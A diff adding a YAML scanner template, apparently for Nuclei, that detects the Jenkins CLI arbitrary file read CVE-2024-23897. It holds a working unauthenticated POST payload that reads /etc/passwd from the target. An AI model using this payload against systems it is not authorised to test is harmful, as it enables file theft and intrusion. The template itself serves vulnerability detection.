@@ -1,0 +1,42 @@
+id: jenkins-unauth-script-console
+
+info:
+  name: Jenkins Unauthenticated CLI Arbitrary File Read
+  author: community
+  severity: high
+  description: |
+    CVE-2024-23897: Jenkins CLI HTTP endpoint (/cli?remoting=false) parses
+    NUL-separated argument segments; a segment of the form @<path> makes the
+    CLI expand the named file as an argument, enabling unauthenticated
+    arbitrary file read. Detection: POST the help command with an @/etc/passwd
+    segment and match the passwd content in the response body.
+  reference:
+    - https://www.jenkins.io/security/advisory/2024-01-24/
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2024-23897
+    cwe-id: CWE-284
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: jenkins
+    product: jenkins
+  tags: cve,cve2024,jenkins,file-read,unauth
+
+http:
+  - method: POST
+    path:
+      - "{{BaseURL}}/cli?remoting=false"
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "\x00help\x00@/etc/passwd"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "root:x:0:0:root:/root:/bin/bash"
